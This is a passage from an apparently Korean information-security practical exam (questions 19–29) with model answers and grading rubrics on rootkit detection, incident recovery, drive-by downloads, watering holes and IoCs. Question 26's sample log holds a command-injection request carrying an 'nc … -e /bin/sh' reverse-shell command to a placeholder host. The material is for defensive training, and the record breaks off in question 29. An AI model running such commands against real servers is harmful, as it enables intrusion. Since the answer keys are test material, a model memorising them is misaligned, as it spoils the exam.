+<p>채점 기준(10점): ① 연결 방향(서버가 먼저 연결) 2점 + 아웃바운드 허용 때문 1점, ② 근거 2개 각 1.5점, ③ 대책 3개 각 1점(Egress 필터링이 없으면 ③ 최대 1점).</p>
+<p>해설: 바인드 셸(Bind Shell)은 서버에 대기 포트를 열어 공격자가 들어오게 하므로 인바운드 규칙에 막히지만, 리버스 셸은 방향이 반대다. 그래서 핵심 대책은 Egress 필터링(Egress Filtering)이다. 답안에서 "4444번 포트가 서버에 열렸다"처럼 쓰면 방향을 거꾸로 이해한 것으로 감점된다.</p>
+</details>
+</section>
+
+<section class="q" id="q20">
+<div class="q-head"><span class="q-no">20</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">루트킷 탐지</span><span class="tag">난이도 상</span></div>
+<p class="q-body">루트킷 탐지에 쓰는 교차 관점 비교 기법을 ① 원리, ② 정적으로 링크된 도구를 외부 매체에서 실행하는 이유, ③ 이 방법으로도 찾기 어려운 경우와 그때의 대안으로 나누어 서술하시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>① 같은 대상(프로세스, 파일, 네트워크 연결, 커널 모듈)을 서로 다른 경로로 조회해 결과를 비교한다. 루트킷은 특정 조회 경로만 조작하므로, 결과가 어긋나는 곳이 은닉의 증거이고 어느 두 경로 사이에서 어긋나는지가 조작된 층을 가리킨다.</li>
+<li>② 감염 시스템의 명령어는 교체되었거나, 동적 링크 라이브러리 선적재(<code>/etc/ld.so.preload</code>)로 조회 함수가 가로채였을 수 있다. 정적 링크 도구는 동적 링커를 거치지 않아 라이브러리 층의 가로채기를 받지 않고, 읽기 전용 외부 매체에 두면 공격자가 교체할 수도 없다.</li>
+<li>③ 적재형 커널 모듈, 곧 LKM(Loadable Kernel Module) 루트킷이 시스템 호출이나 /proc의 내용 자체를 바꾸면 정적 도구도 같은 거짓 결과를 받는다. 이때는 시스템 밖의 관점을 쓴다: 경계 방화벽·네트워크 탭으로 본 연결, 다른 매체로 부팅한 뒤의 디스크 검사(패키지 해시 비교), 메모리 덤프 분석, 커널 오염 값과 커널 메시지 확인.</li>
+</ul>
+<p>채점 기준(10점): ① 3점(다른 경로 비교 2 + 어긋남 = 은닉 1), ② 3점(교체·선적재 회피 2 + 외부 매체 1), ③ 4점(커널 층 한계 2 + 대안 2개 각 1).</p>
+<p>해설: 교차 관점 비교(Cross-View Comparison)의 강점은 시그니처를 몰라도 은닉 자체를 드러낸다는 것이다. 다만 "정적 도구에 보이면 사용자 모드, 정적 도구에도 안 보이고 외부에서만 보이면 커널 모드"라는 판단은 근거의 강도를 말할 뿐 커널 층이 깨끗하다는 증명은 아니다. 관리자 권한이 탈취된 시스템은 결국 재설치한다(21번).</p>
+</details>
+</section>
+
+<section class="q" id="q21">
+<div class="q-head"><span class="q-no">21</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">근절·복구</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<p class="q-body">루트킷이 확인된 리눅스 서버를 "의심 파일만 지우고 재부팅"하지 않고 재설치해야 하는 이유를 쓰고, 재설치·복구할 때 지켜야 할 사항을 세 가지 이상 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>이유: 루트킷이 있다는 것은 공격자가 관리자(root) 권한을 가졌다는 뜻이다. 관리자 권한이면 명령어·라이브러리·커널·로그·점검 도구의 결과까지 조작할 수 있으므로, 찾아낸 것을 지워도 다른 백도어(Backdoor)가 남지 않았다는 것을 그 시스템 안에서 확인할 방법이 없다.</li>
+<li>지킬 사항: ① 재설치 전에 메모리와 디스크 이미지를 확보하고 해시를 기록한다(증거 보존). ② 외부 로그로 침입 경로를 찾아 그 취약점을 패치한 뒤에 서비스에 연결한다. ③ 백업은 침입 시점 이전의 것만 쓴다(침입 후 백업에는 백도어가 들어 있다). ④ 서버에 있던 모든 비밀값(계정 암호, SSH 키, 인증서 개인키[Private Key], DB 접속 정보, API 키)을 교체한다. ⑤ 같은 침해 지표로 다른 서버를 검색하고, 복구 뒤 강화 감시를 한다.</li>
+</ul>
+<p>채점 기준(10점): 이유 4점(root 권한 → 모든 결과 조작 가능 2 + 깨끗함 증명 불가 2), 지킬 사항 3개 각 2점.</p>
+<p>해설: 침해사고(Security Incident) 대응의 근절(Eradication)은 "보이는 것 삭제"가 아니라 "원인과 거점 제거"다. 침입에서 탐지까지의 체류 시간(Dwell Time)이 길수록 더 오래된 백업이 필요하다. 루트킷은 침입 경로를 알려 주지 않으므로 원인 분석은 외부 로그와 확보한 이미지로 한다.</p>
+</details>
+</section>
+
+<section class="q" id="q22">
+<div class="q-head"><span class="q-no">22</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">공격 기법 구분</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<p class="q-body">드라이브 바이 다운로드, 워터링 홀, 스피어 피싱을 ① 각 용어가 가리키는 것(감염 방식, 표적 선택 방식, 전달 방식 중 무엇인지), ② 공격자의 움직임, ③ 로그에서 보이는 특징으로 구분해 서술하시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>드라이브 바이 다운로드: ① 감염 방식. 방문만으로 브라우저·플러그인 취약점을 통해 설치. ② 사이트를 변조하거나 광고에 실어 방문자 누구나를 노린다. ③ 정상 사이트 방문 직후 사용자가 요청하지 않은 도메인으로 리다이렉트 → 랜딩 → 실행 파일 내려받기가 수 초 안에 이어지고, 실행 파일의 부모가 브라우저다.</li>
+<li>워터링 홀: ① 표적 선택 방식. 표적 집단이 자주 찾는 사이트를 골라 변조. ② 찾아가지 않고 기다린다. 표적 IP에만 공격 코드를 주는 선별 전달이 흔하다. ③ 같은 조직 여러 사람이 같은 업계 사이트를 경유해 감염, 외부에서 재현하면 빈 응답.</li>
+<li>스피어 피싱: ① 전달 방식. 특정 표적에게 맞춤형 메일을 보낸다. ② 표적을 찾아간다. ③ 메일 수신 기록 뒤 첨부 실행(문서 프로그램이 부모인 프로세스)이나 링크 클릭.</li>
+</ul>
+<p>채점 기준(9점): 용어마다 ①②③ 각 1점. 워터링 홀과 드라이브 바이 다운로드를 "같은 것"이라고만 쓰면 해당 두 용어의 ① 0점.</p>
+<p>해설: 세 용어는 서로 배타적인 분류가 아니라 보는 각도가 다르다. 워터링 홀(Watering Hole)의 마지막 단계가 드라이브 바이 다운로드(Drive-by Download)인 경우가 많고, 스피어 피싱(Spear Phishing) 메일의 링크가 드라이브 바이 다운로드 페이지로 이어지기도 한다. 문제에 "표적 집단이 찾는 사이트"가 나오면 워터링 홀, "방문만으로"가 강조되면 드라이브 바이 다운로드로 답한다.</p>
+</details>
+</section>
+
+<section class="q" id="q23">
+<div class="q-head"><span class="q-no">23</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">워터링 홀</span><span class="tag">난이도 상</span></div>
+<p class="q-body">회사 직원 여러 명이 같은 협회 사이트를 방문한 뒤 감염되었으나, 외부 점검 업체는 그 사이트에서 악성코드를 찾지 못했다. ① 점검 업체가 찾지 못한 가능한 이유를 쓰고, ② 회사가 이를 확인할 수 있는 방법 두 가지를 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>① 유포 서버가 요청의 출발지 IP(또는 브라우저 언어, 사용자 에이전트[User-Agent], 방문 횟수)를 보고 표적 조직에서 온 방문자에게만 공격 코드를 주고, 나머지에는 빈 응답이나 정상 응답을 주었기 때문이다(선별 전달). 또는 공격자가 이미 변조 코드를 내렸거나, 사이트가 변조한 파일은 그대로 두고 외부 유포 서버의 응답만 바꾸었을 수 있다.</li>
+<li>② 방법: (가) 회사 프록시(Proxy) 로그에서 감염 직원들이 받은 외부 스크립트·파일의 응답 크기와 Content-Type을 확인하고, 같은 URL을 외부 분석 환경에서 요청한 결과(크기)와 비교한다. (나) 협회 운영자에게 통보하고 서버의 실제 파일을 저장소·배포본과 비교(diff, 해시)해 추가된 코드를 찾는다. (다) 감염 PC의 브라우저 캐시·EDR 기록에서 실제로 받은 스크립트를 확보한다.</li>
+</ul>
+<p>채점 기준(10점): ① 선별 전달 4점(기준 예시 포함 시 만점), 그 밖의 가능성 1점. ② 방법 2개 각 2.5점.</p>
+<p>해설: 외부 재현 실패는 "정상"의 근거가 아니다. 워터링 홀은 노출을 줄여 오래 쓰려고 표적만 고르는 설계이므로, 표적 쪽 기록(프록시 로그, 단말 기록)이 가장 강한 증거다. 회사 IP에서 같은 URL을 다시 요청하는 것은 공격자에게 탐지 사실을 알릴 수 있고 감염 위험이 있으므로 격리된 분석 환경에서만 한다.</p>
+</details>
+</section>
+
+<section class="q" id="q24">
+<div class="q-head"><span class="q-no">24</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">악성코드 분석</span><span class="tag">난이도 중</span></div>
+<p class="q-body">① 정적 분석과 동적 분석의 차이를 방법·장점·한계로 비교하고, ② 샌드박스에서 실행했는데 아무 행위도 관찰되지 않은 경우의 가능한 원인 두 가지와 대응을 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>① 정적 분석(Static Analysis): 실행하지 않고 해시·파일 형식·문자열·임포트 함수·디스어셈블 결과를 본다. 안전하고 실행되지 않는 코드 경로까지 볼 수 있지만 패킹·암호화·난독화(Obfuscation)되면 내용이 보이지 않는다. 동적 분석(Dynamic Analysis): 격리 환경에서 실행하며 프로세스·파일·레지스트리·네트워크 변화를 관찰한다. 패킹과 무관하게 실제 행위를 보지만, 실행된 경로만 보이고 분석 환경 회피에 속을 수 있으며 격리에 실패하면 감염된다.</li>
+<li>② 원인: (가) 분석 환경 회피 — 가상 머신 흔적(가상화 도구 프로세스, 가상 NIC[Network Interface Card] 주소), 적은 CPU·메모리, 사용자 활동 부재를 확인하고 멈춤. (나) 시간 지연 — 분석 시간보다 길게 잠든 뒤 동작. (다) 조건부 동작 — 특정 언어·지역·도메인 가입 환경, C&amp;C 응답이 있어야 다음 단계 진행. 대응: 실행 시간 연장, 실제 사용 흔적이 있는 환경 구성, 가짜 인터넷 서비스로 통신 응답 제공, 정적 분석(문자열·임포트)으로 숨은 기능 확인.</li>
+</ul>
+<p>채점 기준(10점): ① 6점(방법 2 + 장점 2 + 한계 2), ② 원인 2개 각 1점 + 대응 2점.</p>
+<p>해설: 정적 분석과 동적 분석은 서로를 보완한다. 샌드박스(Sandbox)의 "행위 없음"은 "이 환경에서는 행동하지 않았음"일 뿐이다. 표본은 인터넷·사내망과 분리된 환경에서만 실행하고, 외부 평판 서비스에는 파일이 아니라 해시를 먼저 조회한다.</p>
+</details>
+</section>
+
+<section class="q" id="q25">
+<div class="q-head"><span class="q-no">25</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">침해 지표</span><span class="tag">난이도 상</span></div>
+<p class="q-body">사고 PC 한 대를 분석해 악성 파일의 해시값을 얻었다. ① 해시값만으로 차단·탐지할 때의 한계를 쓰고, ② 함께 추출해야 할 지표의 종류를 세 가지 이상 예와 함께 쓰고, ③ 이 지표로 사고 범위를 확정하는 절차를 서술하시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>① 해시는 파일이 한 바이트만 달라져도 바뀐다. 공격자가 다시 컴파일하거나 패킹을 바꾸면 같은 기능의 악성코드도 탐지되지 않는다. 또 파일 없이 메모리에서만 도는 악성코드에는 쓸 수 없다.</li>
+<li>② 지표: IP 주소(C&amp;C·유포지), 도메인 이름, 네트워크 아티팩트(Artifact: URL 경로 /gate.php, 고정 User-Agent, 비콘 주기), 호스트 아티팩트(설치 경로, Run 키·예약 작업 이름, 뮤텍스), 행위(웹 서버 계정이 셸을 띄워 외부 연결, 브라우저가 임시 폴더 실행 파일을 실행).</li>
+<li>③ 절차: 지표를 추출해 프록시·DNS·방화벽·EDR·SIEM 기록을 전사 검색 → 일치한 시스템을 감염(공격 코드·실행 파일·비콘 있음)과 노출(접속만 있음)로 분류 → 새로 찾은 감염 시스템을 분석해 새 지표를 얻고 다시 검색 → 새 지표·새 감염이 더 나오지 않을 때 범위 확정 → 그 뒤 한꺼번에 격리·근절.</li>
+</ul>
+<p>채점 기준(10점): ① 3점, ② 종류 3개 이상 각 1점(예 없이 종류만 쓰면 각 0.5점), ③ 4점(전사 검색 1 + 분류 1 + 반복 1 + 확정 후 일괄 근절 1).</p>
+<p>해설: 지표는 해시 → IP → 도메인 → 아티팩트 → 도구 → TTP(Tactics, Techniques, and Procedures) 순으로 공격자가 바꾸기 어려워진다(고통의 피라미드[Pyramid of Pain]). 위로 갈수록 탐지 규칙을 만들기 어렵지만 오래 살아남는다. 범위를 확정하기 전에 한 대씩 치료하면 공격자가 눈치채고 다른 거점으로 옮겨 간다.</p>
+</details>
+</section>
+
+<!-- ====================================================== 실무형 -->
+<h2 id="p3">실무형</h2>
+
+<section class="q" id="q26">
+<div class="q-head"><span class="q-no">26</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">리버스 셸 사고 분석</span><span class="tag">난이도 상</span><span class="tag hot">빈출</span></div>
+<p class="q-body">웹 서버 web03(10.0.0.17, Apache, 서버 시간대 KST)에서 수집한 기록이다. 물음에 답하시오.</p>
+<div class="q-box"><pre><code>[A] /var/log/apache2/access.log
+198.51.100.140 - - [09/Dec/2026:01:15:20 +0900] "GET /cgi-bin/nslookup.cgi?domain=example.com HTTP/1.1" 200 731 "-" "python-requests/2.31.0"
+198.51.100.140 - - [09/Dec/2026:01:17:42 +0900] "GET /cgi-bin/nslookup.cgi?domain=example.com%7Cid HTTP/1.1" 200 54 "-" "python-requests/2.31.0"
+198.51.100.140 - - [09/Dec/2026:01:22:05 +0900] "GET /cgi-bin/nslookup.cgi?domain=example.com%7Cnc%20198.51.100.140%209001%20-e%20%2Fbin%2Fsh HTTP/1.1" 200 0 "-" "python-requests/2.31.0"
+
+[B] /var/log/audit/audit.log
+type=EXECVE msg=audit(1796746662.381:7710): argc=3 a0="sh" a1="-c" a2=6E736C6F6F6B7570206578616D706C652E636F6D7C6964
+type=SYSCALL msg=audit(1796746662.381:7710): arch=c000003e syscall=59 success=yes exit=0 ... ppid=2301 pid=2388 auid=4294967295 uid=33 ... comm="sh" exe="/usr/bin/dash" key="web_exec"
+
+[C] /var/log/kern.log
+Dec  9 01:22:05 web03 kernel: [40211.118342] WEB-OUT IN= OUT=eth0 SRC=10.0.0.17 DST=198.51.100.140 LEN=60 ... PROTO=TCP SPT=38810 DPT=9001 ... SYN URGP=0 UID=33 GID=33
+
+[D] SIEM 경보
+2026-12-08T16:58:10Z host=web03 rule="Shell with outbound network connection" process=sh dst=198.51.100.140:9001</code></pre></div>
+<p class="q-body">(1) 이 사고에서 일어난 공격 두 가지를 순서대로 쓰고 각각의 근거가 된 기록(기호와 내용)을 쓰시오. (2) [B]의 a2 값을 해석하고, 왜 이런 형태로 기록되었는지 쓰시오. (3) [A]~[D]를 KST 타임라인으로 정리하고, 첫 명령 실행에서 탐지까지 걸린 시간을 쓰시오. (4) 격리·근절·재발 방지 대책을 각각 하나 이상 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>(1) ① 운영체제 명령 삽입: [A] 2행의 domain 값에 <code>%7C</code>(파이프)와 id가 붙었고 응답 54바이트(id 출력 길이), [B]에서 같은 초에 웹 서버 계정(uid=33, auid unset)이 <code>sh -c</code>로 그 명령을 실행. ② 리버스 셸: [A] 3행의 domain 값이 <code>example.com|nc 198.51.100.140 9001 -e /bin/sh</code>(셸을 외부 9001번 연결에 붙이는 명령), [C]에서 같은 초에 UID 33이 198.51.100.140:9001로 SYN, [D]에서 셸 프로세스의 외부 연결 경보.</li>
+<li>(2) a2는 <code>nslookup example.com|id</code>의 16진수다. 인자에 공백이 있으면 auditd는 로그 구분을 깨지 않도록 문자열 대신 16진수로 기록한다. <code>ausearch -i</code>로 풀어 볼 수 있다.</li>
+<li>(3) 01:15:20 정상 형태 요청(정찰·기능 확인) → 01:17:42 명령 삽입 성공([A] 2행, [B] 1796746662 = 12-09 01:17:42) → 01:22:05 리버스 셸 명령과 아웃바운드 연결([A] 3행, [C]) → 01:58:10 탐지([D] 16:58:10Z + 9시간 = 12-09 01:58:10). 첫 명령 실행에서 탐지까지 40분 28초(셸 성립부터는 36분 5초).</li>
+<li>(4) 격리: 198.51.100.140을 경계 방화벽에서 차단, web03을 격리 VLAN(Virtual LAN, 논리적으로 나눈 LAN[Local Area Network])으로 옮기고 nslookup.cgi 접근 차단(증거 보존 뒤 셸 프로세스 종료). 근절: nslookup.cgi의 입력 검증(도메인 형식 허용 목록)과 셸 호출 제거, 셸 세션에서 설치된 파일·cron 등 지속성(Persistence) 장치 확인·제거. 재발 방지: 웹 서버 계정의 아웃바운드 허용 목록(Egress 필터링), 웹 방화벽(WAF, Web Application Firewall) 규칙, execve 감사 유지·경보.</li>
+</ul>
+<p>채점 기준(20점): (1) 공격 2개 각 2점 + 근거 각 2점 = 8점(근거에 기호와 값이 없으면 각 1점). (2) 해석 2점 + 16진수 이유 2점. (3) 타임라인 순서 3점(UTC 변환 오류 시 1점) + 소요 시간 2점(40분 28초 또는 36분 5초 중 기준을 밝힌 값). (4) 세 항목 각 1점.</p>
+<p>해설: 같은 초에 찍힌 웹 로그·감사 로그·커널 로그가 서로의 근거가 된다. 인과를 주장할 때는 시각만이 아니라 UID 33(www-data), 목적지 198.51.100.140:9001 같은 공통값을 둘 이상 짚는다. [D]는 UTC이므로 날짜가 12-08로 보이지만 KST로는 12-09다. 이 변환을 놓치면 탐지가 침입보다 9시간 앞선 모순된 타임라인이 된다. nc의 <code>-e</code>는 연결에 프로그램을 붙이는 옵션으로, 그래서 [D]의 프로세스 이름이 sh다.</p>
+</details>
+</section>
+
+<section class="q" id="q27">
+<div class="q-head"><span class="q-no">27</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">루트킷 판단</span><span class="tag">난이도 상</span></div>
+<p class="q-body">경계 방화벽에서 db03(10.0.0.31)이 203.0.113.200의 8443번으로 10분마다 새 연결을 여는 것이 확인되었다. 담당자는 db03에서 읽기 전용 매체의 정적 도구로 다음을 확인했다. 그림 K18-P2는 결과를 정리한 것이다. 물음에 답하시오.</p>
+<div class="q-box"><pre><code># ss -tanp | grep -c 203.0.113.200
+0
+# /mnt/ir/bin/busybox netstat -tanp | grep -c 203.0.113.200
+0
+# /mnt/ir/bin/busybox cat /etc/ld.so.preload
+cat: can't open '/etc/ld.so.preload': No such file or directory
+# /mnt/ir/bin/busybox cat /proc/sys/kernel/tainted
+12288
+# /mnt/ir/bin/busybox dmesg | grep -i taint
+[ 3601.552310] ksym_cache: loading out-of-tree module taints kernel.
+[ 3601.552791] ksym_cache: module verification failed: signature and/or required key missing - tainting kernel
+# /mnt/ir/bin/busybox grep -c ksym_cache /proc/modules
+0
+# /mnt/ir/bin/busybox uptime
+ 14:20:31 up 5:20,  0 users,  load average: 0.08, 0.05, 0.01</code></pre></div>
+<figure class="fig">
+<svg viewBox="0 0 720 170" role="img" xmlns="http://www.w3.org/2000/svg"><title>db03에 대한 세 관점의 조회 결과</title><defs></defs>
+<rect x="200" y="10" width="160" height="40" rx="6" class="bx-proc"/><text x="280" y="35" class="t-c t-b">경계 방화벽</text>
+<rect x="370" y="10" width="160" height="40" rx="6" class="bx-proc"/><text x="450" y="35" class="t-c t-b">정적 도구</text>
+<rect x="540" y="10" width="170" height="40" rx="6" class="bx-cipher"/><text x="625" y="35" class="t-c t-b">시스템 도구</text>
+<rect x="10" y="62" width="180" height="40" rx="6" class="bx"/><text x="100" y="87" class="t-c t-sk">203.0.113.200:8443 연결</text>
+<rect x="10" y="114" width="180" height="40" rx="6" class="bx"/><text x="100" y="139" class="t-c t-sk">ld.so.preload 파일</text>
+<text x="280" y="88" class="t-c t-b">보임</text><text x="450" y="88" class="t-c t-bad">안 보임</text><text x="625" y="88" class="t-c t-bad">안 보임</text>
+<text x="280" y="140" class="t-c t-s">(볼 수 없음)</text><text x="450" y="140" class="t-c t-b">없음</text><text x="625" y="140" class="t-c t-s">(확인 안 함)</text>
+<path d="M10 108 L710 108" class="ln-thin"/>
+</svg>
+<figcaption><b>그림 K18-P2</b> db03에 대한 관점별 결과</figcaption>
+</figure>
+<p class="q-body">(1) 은닉이 일어난 층을 판단하고 근거를 쓰시오. (2) tainted 값 12288을 해석하시오. (3) 의심 모듈이 적재된 시각은 현재(14:20:31)로부터 대략 몇 시간 몇 분 전이며 몇 시 무렵인지 쓰시오(부팅 후 5시간 20분이 지났다). (4) 다음 조치를 순서대로 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>(1) 커널 층(적재형 커널 모듈, LKM). 근거: 외부 방화벽에는 연결이 보이는데 동적 링크와 무관한 정적 도구로도 보이지 않는다. ld.so.preload가 없어 라이브러리 선적재형은 아니다. 커널이 돌려주는 정보 자체가 조작된 것으로 본다. 또 서명 없는 트리 밖 모듈의 적재 기록이 있는데 현재 모듈 목록(/proc/modules)에는 그 이름이 없다.</li>
+<li>(2) 12288 = 8192(비트 13, 서명 검증을 통과하지 못한 모듈) + 4096(비트 12, 커널 소스 트리 밖에서 빌드된 모듈). 그런 모듈이 이번 부팅 이후 적재된 적이 있다는 뜻이며, 재부팅 전까지 지워지지 않는다.</li>
+<li>(3) 부팅 후 3601초(약 1시간 0분) 시점에 적재. 현재는 부팅 후 5시간 20분이므로 약 4시간 20분 전, 곧 10:00 무렵(부팅 시각 09:00 무렵 + 1시간).</li>
+<li>(4) ① 네트워크 격리(203.0.113.200 차단, 전원은 유지) → ② 메모리 덤프 확보(숨은 모듈·프로세스는 메모리에만 온전히 있다)와 해시 기록 → ③ 디스크 이미지 확보 → ④ 10:00 전후의 외부 로그(인증·접속·방화벽)로 침입 경로와 같은 지표의 다른 서버 확인 → ⑤ 깨끗한 매체로 재설치, 침입 경로 패치, 침입 이전 백업으로 데이터 복구 → ⑥ DB 계정·서버 계정 암호, SSH 키 등 모든 비밀값 교체 → ⑦ 강화 감시와 보고.</li>
+</ul>
+<p>채점 기준(20점): (1) 커널 층 판단 3점 + 근거 3점(정적 도구도 못 봄 2, 모듈 목록 불일치 1). (2) 4점(두 비트 각 2). (3) 4점(경과 시간 2 + 시각 2, ±5분 인정). (4) 6점(메모리를 전원 차단·재설치보다 먼저 2, 재설치 2, 비밀값 교체·범위 확인 2).</p>
+<p>해설: 교차 관점 비교(Cross-View Comparison)에서 "정적 도구에도 안 보이고 외부에서만 보인다"는 결과는 커널 모듈(LKM, Loadable Kernel Module) 루트킷의 전형적 모양이다. 이 경우 시스템 안의 어떤 도구도 믿을 수 없으므로 메모리 포렌식과 다른 매체로 부팅한 뒤의 디스크 분석이 필요하다. 전원을 먼저 끄면 커널 메모리에만 있는 모듈의 흔적과 진행 중인 연결 정보를 잃는다. 커널 메시지의 모듈 이름은 은닉된 뒤에도 남는 단서이므로 증거로 함께 보존한다.</p>
+</details>
+</section>
+
+<section class="q" id="q28">
+<div class="q-head"><span class="q-no">28</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">드라이브 바이 다운로드</span><span class="tag">난이도 상</span><span class="tag hot">빈출</span></div>
+<p class="q-body">사내 PC 10.30.1.50의 사용자는 "여행 사이트에서 일정만 봤다"고 한다. 프록시 로그(Squid 기본 형식)와 PC의 Sysmon 기록이다. 1796878991은 2026-12-10 14:03:11 KST다. 물음에 답하시오.</p>
+<div class="q-box"><pre><code>[A] 프록시 로그
+① 1796878991.020    210 10.30.1.50 TCP_MISS/200 35120 GET http://travel.example.com/ - HIER_DIRECT/203.0.113.61 text/html
+② 1796878991.388     61 10.30.1.50 TCP_MISS/302 380 GET http://go.example.net/r?c=19 - HIER_DIRECT/203.0.113.62 text/html
+③ 1796878991.601    187 10.30.1.50 TCP_MISS/200 7741 GET http://198.51.100.201/k/index.php - HIER_DIRECT/198.51.100.201 text/html
+④ 1796878992.854    402 10.30.1.50 TCP_MISS/200 22016 GET http://198.51.100.201/k/p.bin - HIER_DIRECT/198.51.100.201 application/octet-stream
+⑤ 1796878994.112    590 10.30.1.50 TCP_MISS/200 311296 GET http://198.51.100.201/k/logo.png - HIER_DIRECT/198.51.100.201 application/x-dosexec
+⑥ 1796879294.330     95 10.30.1.50 TCP_MISS/200 48 POST http://upd-chk.example.org/c.php - HIER_DIRECT/198.51.100.202 text/plain
+⑦ 1796879595.918     97 10.30.1.50 TCP_MISS/200 48 POST http://upd-chk.example.org/c.php - HIER_DIRECT/198.51.100.202 text/plain
+⑧ 1796879894.501     92 10.30.1.50 TCP_MISS/200 48 POST http://upd-chk.example.org/c.php - HIER_DIRECT/198.51.100.202 text/plain
+
+[B] Sysmon (UtcTime, ID, Image, 내용)
+2026-12-10 05:03:14.300  11  C:\Program Files\Internet Explorer\iexplore.exe  파일 생성 C:\Users\lee\AppData\Local\Temp\lgo1.exe
+2026-12-10 05:03:14.702   1  C:\Users\lee\AppData\Local\Temp\lgo1.exe  프로세스 생성, 부모 iexplore.exe</code></pre></div>
+<p class="q-body">(1) 공격 유형을 쓰고, 사용자 조작 없이 감염되었다고 판단하는 근거 세 가지를 쓰시오. (2) 경유지, 중간 리다이렉트, 유포지, C&amp;C에 해당하는 주소를 각각 쓰시오. (3) ①에서 ⑤까지 걸린 시간과 ⑥~⑧의 통신 주기를 계산하시오. (4) 같은 공격에 영향받은 다른 PC를 찾는 명령을 작성하고, 대응 방안을 쓰시오.</p>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>(1) 드라이브 바이 다운로드. 근거: ① 정상 사이트 방문 0.4초 뒤 사용자가 연 적 없는 도메인으로 302 리다이렉트, 이어 IP 주소 서버의 랜딩 페이지와 이진 공격 코드가 자동으로 이어짐. ② ①부터 실행 파일 내려받기(⑤)까지 약 3.1초로 사람이 클릭할 시간이 아니다. ③ [B]에서 실행 파일의 부모가 탐색기가 아니라 브라우저(iexplore.exe)다. 브라우저의 실행 흐름이 취약점 공격으로 넘어갔다는 뜻이다. 덧붙여 ⑤는 이름이 .png인데 Content-Type이 실행 파일이다(확장자 위장).</li>
+<li>(2) 경유지: travel.example.com(203.0.113.61). 중간 리다이렉트: go.example.net(203.0.113.62). 유포지: 198.51.100.201. C&amp;C: upd-chk.example.org(198.51.100.202).</li>
+<li>(3) ①→⑤: 1796878994.112 − 1796878991.020 = 3.092초. 주기: ⑥→⑦ 301.588초, ⑦→⑧ 298.583초, 평균 약 300초(5분). [B]의 UtcTime 05:03:14는 KST 14:03:14로 ⑤(14:03:14.112) 직후다.</li>
+<li>(4) 명령 예: <code>zcat -f /var/log/squid/access.log* | grep -E '198\.51\.100\.20[12]|go\.example\.net|upd-chk\.example\.org' | awk '{print $3, $7}' | sort | uniq -c</code>. 대응: 감염 PC 격리, 유포지·C&amp;C·중간 리다이렉트 주소 차단(프록시·DNS·방화벽), 메모리와 lgo1.exe 확보 후 분석·PC 재설치, 사용자 계정 암호 교체, 경유지 운영자에게 변조 통보, 브라우저·플러그인 패치와 지원 종료 브라우저 제거, 검색에서 찾은 PC를 감염(⑤·⑥ 있음)과 노출(③까지만)로 나눠 조치.</li>
+</ul>
+<p>채점 기준(20점): (1) 유형 2점 + 근거 3개 각 2점. (2) 주소 4개 각 1점. (3) ①→⑤ 2점 + 주기 2점. (4) 명령 2점(지표로 IP별 집계하면 인정) + 대응 2점(차단·격리·패치 중 둘 이상).</p>
+<p>해설: Squid 기본 로그에는 Referer가 없으므로 사이트 사이의 연결은 시각 간격과 순서로 잇는다. 경유지는 피해자이므로 차단 목록이 아니라 통보 대상이다. 정규식 <code>20[12]</code>는 201과 202를 함께 잡는다. 비콘(Beacon)의 주기가 일정하고 요청·응답 크기(48바이트)가 같다는 점이 자동 통신의 근거이며, 이 주기와 URL은 다른 PC 검색의 침해 지표(IoC, Indicator of Compromise)가 된다.</p>
+</details>
+</section>
+
+<section class="q" id="q29">
+<div class="q-head"><span class="q-no">29</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">워터링 홀</span><span class="tag">난이도 상</span></div>
+<p class="q-body">연구기관 A(출구 공인 IP 192.0.2.0/24)의 직원 세 명이 같은 날 감염되었다. 세 사람 모두 연구자 커뮤니티 포털(portal.example.org)을 방문했다. A 기관의 기록과 포털 운영자가 협조해 제공한 기록이다. 물음에 답하시오.</p>
+<div class="q-box"><pre><code>[A] A 기관 프록시 로그(일부, 세 사람 모두 같은 형태)
+1796… 10.40.2.11 TCP_MISS/200 48210 GET http://portal.example.org/assets/main.js - HIER_DIRECT/203.0.113.90 application/javascript
